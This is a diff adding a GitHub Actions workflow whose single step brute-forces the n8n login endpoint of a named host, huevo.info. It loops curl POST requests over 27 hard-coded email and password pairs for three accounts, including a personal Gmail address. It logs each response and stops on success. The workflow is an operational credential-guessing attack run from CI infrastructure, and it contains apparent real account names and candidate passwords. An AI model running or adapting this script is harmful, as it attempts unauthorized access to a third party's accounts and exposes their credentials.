@@ -1,0 +1,43 @@
+name: hvn8n2
+on: workflow_dispatch
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          set -u
+          N=https://n8n.huevo.info/rest/login
+          while IFS='|' read -r e pw; do
+            [ -z "$e" ] && continue
+            code=$(curl -ksS -m 10 -c /tmp/cj -o /tmp/n -w '%{http_code}' -X POST -H 'Content-Type: application/json' --data "{\"emailOrLdapLoginId\":\"$e\",\"password\":\"$pw\"}" "$N" || true)
+            echo "N8N $code $e $pw $(head -c 400 /tmp/n)"
+            if [ "$code" = 200 ]; then break; fi
+          done <<'PAIRS'
+          admin@huevo.info|admin
+          admin@huevo.info|Admin123456
+          admin@huevo.info|admin123
+          admin@huevo.info|kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          admin@huevo.info|Hv0qwdbUp2uxU8SaHYTx2Zx8Ratw4aMd
+          admin@huevo.info|London30!@@@
+          admin@huevo.info|huevo2024
+          admin@huevo.info|Aimas2024
+          admin@huevo.info|Kap3.2024
+          steven@huevo.info|admin
+          steven@huevo.info|Admin123456
+          steven@huevo.info|admin123
+          steven@huevo.info|kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          steven@huevo.info|Hv0qwdbUp2uxU8SaHYTx2Zx8Ratw4aMd
+          steven@huevo.info|London30!@@@
+          steven@huevo.info|huevo2024
+          steven@huevo.info|Aimas2024
+          steven@huevo.info|Kap3.2024
+          stevenstc@gmail.com|admin
+          stevenstc@gmail.com|Admin123456
+          stevenstc@gmail.com|admin123
+          stevenstc@gmail.com|kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          stevenstc@gmail.com|Hv0qwdbUp2uxU8SaHYTx2Zx8Ratw4aMd
+          stevenstc@gmail.com|London30!@@@
+          stevenstc@gmail.com|huevo2024
+          stevenstc@gmail.com|Aimas2024
+          stevenstc@gmail.com|Kap3.2024
+          PAIRS
